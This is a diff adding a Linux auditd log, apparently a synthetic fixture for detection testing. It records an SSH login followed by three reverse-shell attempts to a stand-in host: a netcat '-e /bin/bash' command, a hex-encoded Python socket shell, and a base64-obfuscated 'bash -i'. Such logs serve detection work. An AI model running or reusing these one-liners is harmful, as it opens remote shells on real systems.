@@ -1,0 +1,38 @@
+type=USER_AUTH msg=audit(1796634000.000:1000): pid=1490 uid=0 auid=4294967295 ses=4294967295 subj=unconfined msg='op=PAM:authentication acct="alice" exe="/usr/sbin/sshd" hostname=203.0.113.50 addr=203.0.113.50 terminal=ssh res=success'
+type=USER_LOGIN msg=audit(1796634000.211:1001): pid=1490 uid=0 auid=1001 ses=4 subj=unconfined msg='op=login acct="alice" exe="/usr/sbin/sshd" hostname=203.0.113.50 addr=203.0.113.50 terminal=ssh res=success'
+type=SYSCALL msg=audit(1796634000.422:1002): arch=c000003e syscall=59 success=yes exit=0 a0=55d4c1b2e0a0 a1=55d4c1b2f2c0 a2=55d4c1b30010 a3=8 items=2 ppid=1495 pid=1501 auid=1001 uid=1001 gid=1001 euid=1001 suid=1001 fsuid=1001 egid=1001 sgid=1001 fsgid=1001 tty=pts0 ses=4 comm="bash" exe="/usr/bin/bash" subj=unconfined key="exec"
+type=EXECVE msg=audit(1796634000.422:1002): argc=1 a0="-bash"
+type=CWD msg=audit(1796634000.422:1002): cwd="/home/alice"
+type=PATH msg=audit(1796634000.422:1002): item=0 name="/usr/bin/bash" inode=400007 dev=08:02 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL cap_fp=0 cap_fi=0 cap_fe=0 cap_fver=0 cap_frootid=0
+type=PATH msg=audit(1796634000.422:1002): item=1 name="/lib64/ld-linux-x86-64.so.2" inode=400014 dev=08:02 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL cap_fp=0 cap_fi=0 cap_fe=0 cap_fver=0 cap_frootid=0
+type=PROCTITLE msg=audit(1796634000.422:1002): proctitle="-bash"
+type=EOE msg=audit(1796634000.422:1002):
+type=SYSCALL msg=audit(1796634000.633:1003): arch=c000003e syscall=59 success=yes exit=0 a0=55d4c1b2e0a0 a1=55d4c1b2f2c0 a2=55d4c1b30010 a3=8 items=2 ppid=1501 pid=1630 auid=1001 uid=1001 gid=1001 euid=1001 suid=1001 fsuid=1001 egid=1001 sgid=1001 fsgid=1001 tty=pts0 ses=4 comm="nc.openbsd" exe="/usr/bin/nc.openbsd" subj=unconfined key="exec"
+type=EXECVE msg=audit(1796634000.633:1003): argc=5 a0="nc" a1="198.51.100.23" a2="4444" a3="-e" a4="/bin/bash"
+type=CWD msg=audit(1796634000.633:1003): cwd="/home/alice"
+type=PATH msg=audit(1796634000.633:1003): item=0 name="/usr/bin/nc.openbsd" inode=400021 dev=08:02 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL cap_fp=0 cap_fi=0 cap_fe=0 cap_fver=0 cap_frootid=0
+type=PATH msg=audit(1796634000.633:1003): item=1 name="/lib64/ld-linux-x86-64.so.2" inode=400028 dev=08:02 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL cap_fp=0 cap_fi=0 cap_fe=0 cap_fver=0 cap_frootid=0
+type=PROCTITLE msg=audit(1796634000.633:1003): proctitle=6E63003139382E35312E3130302E32330034343434002D65002F62696E2F62617368
+type=EOE msg=audit(1796634000.633:1003):
+type=SYSCALL msg=audit(1796634000.844:1004): arch=c000003e syscall=59 success=yes exit=0 a0=55d4c1b2e0a0 a1=55d4c1b2f2c0 a2=55d4c1b30010 a3=8 items=2 ppid=1501 pid=1631 auid=1001 uid=1001 gid=1001 euid=1001 suid=1001 fsuid=1001 egid=1001 sgid=1001 fsgid=1001 tty=pts0 ses=4 comm="python3.12" exe="/usr/bin/python3.12" subj=unconfined key="exec"
+type=EXECVE msg=audit(1796634000.844:1004): argc=3 a0="python3" a1="-c" a2=696D706F727420736F636B65742C6F732C7074793B733D736F636B65742E736F636B657428293B732E636F6E6E6563742828273139382E35312E3130302E3233272C34343329293B5B6F732E6475703228732E66696C656E6F28292C662920666F72206620696E2028302C312C32295D3B7074792E737061776E28272F62696E2F626173682729
+type=CWD msg=audit(1796634000.844:1004): cwd="/home/alice"
+type=PATH msg=audit(1796634000.844:1004): item=0 name="/usr/bin/python3.12" inode=400035 dev=08:02 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL cap_fp=0 cap_fi=0 cap_fe=0 cap_fver=0 cap_frootid=0
+type=PATH msg=audit(1796634000.844:1004): item=1 name="/lib64/ld-linux-x86-64.so.2" inode=400042 dev=08:02 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL cap_fp=0 cap_fi=0 cap_fe=0 cap_fver=0 cap_frootid=0
+type=PROCTITLE msg=audit(1796634000.844:1004): proctitle=707974686F6E33002D6300696D706F727420736F636B65742C6F732C7074793B733D736F636B65742E736F636B657428293B732E636F6E6E6563742828273139382E35312E3130302E3233272C34343329293B5B6F732E6475703228732E66696C656E6F28292C662920666F72206620696E2028302C312C32295D3B7074792E
+type=EOE msg=audit(1796634000.844:1004):
+type=SYSCALL msg=audit(1796634001.055:1005): arch=c000003e syscall=42 success=yes exit=0 a0=3 a1=7ffe5c3a1b20 a2=10 a3=0 items=0 ppid=1501 pid=1631 auid=1001 uid=1001 gid=1001 euid=1001 suid=1001 fsuid=1001 egid=1001 sgid=1001 fsgid=1001 tty=pts0 ses=4 comm="python3.12" exe="/usr/bin/python3.12" subj=unconfined key="net"
+type=SOCKADDR msg=audit(1796634001.055:1005): saddr=020001BBC63364170000000000000000
+type=PROCTITLE msg=audit(1796634001.055:1005): proctitle=707974686F6E33002D6300696D706F727420736F636B65742C6F732C7074793B733D736F636B65742E736F636B657428293B732E636F6E6E6563742828273139382E35312E3130302E3233272C34343329293B5B6F732E6475703228732E66696C656E6F28292C662920666F72206620696E2028302C312C32295D3B7074792E
+type=EOE msg=audit(1796634001.055:1005):
+type=SYSCALL msg=audit(1796634001.266:1006): arch=c000003e syscall=59 success=yes exit=0 a0=55d4c1b2e0a0 a1=55d4c1b2f2c0 a2=55d4c1b30010 a3=8 items=2 ppid=1501 pid=1632 auid=1001 uid=1001 gid=1001 euid=1001 suid=1001 fsuid=1001 egid=1001 sgid=1001 fsgid=1001 tty=pts0 ses=4 comm="bash" exe="/usr/bin/bash" subj=unconfined key="exec"
+type=EXECVE msg=audit(1796634001.266:1006): argc=3 a0="bash" a1="-c" a2=6563686F20596D467A6143417461513D3D207C20626173653634202D64207C2062617368
+type=CWD msg=audit(1796634001.266:1006): cwd="/home/alice"
+type=PATH msg=audit(1796634001.266:1006): item=0 name="/usr/bin/bash" inode=400049 dev=08:02 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL cap_fp=0 cap_fi=0 cap_fe=0 cap_fver=0 cap_frootid=0
+type=PATH msg=audit(1796634001.266:1006): item=1 name="/lib64/ld-linux-x86-64.so.2" inode=400056 dev=08:02 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL cap_fp=0 cap_fi=0 cap_fe=0 cap_fver=0 cap_frootid=0
+type=PROCTITLE msg=audit(1796634001.266:1006): proctitle=62617368002D63006563686F20596D467A6143417461513D3D207C20626173653634202D64207C2062617368
+type=EOE msg=audit(1796634001.266:1006):
+type=SYSCALL msg=audit(1796634001.477:1007): arch=c000003e syscall=42 success=no exit=-115 a0=3 a1=7ffe5c3a1b20 a2=10 a3=0 items=0 ppid=1632 pid=1633 auid=1001 uid=1001 gid=1001 euid=1001 suid=1001 fsuid=1001 egid=1001 sgid=1001 fsgid=1001 tty=pts0 ses=4 comm="bash" exe="/usr/bin/bash" subj=unconfined key="net"
+type=SOCKADDR msg=audit(1796634001.477:1007): saddr=020020FBC63364170000000000000000
+type=PROCTITLE msg=audit(1796634001.477:1007): proctitle="bash"
+type=EOE msg=audit(1796634001.477:1007):
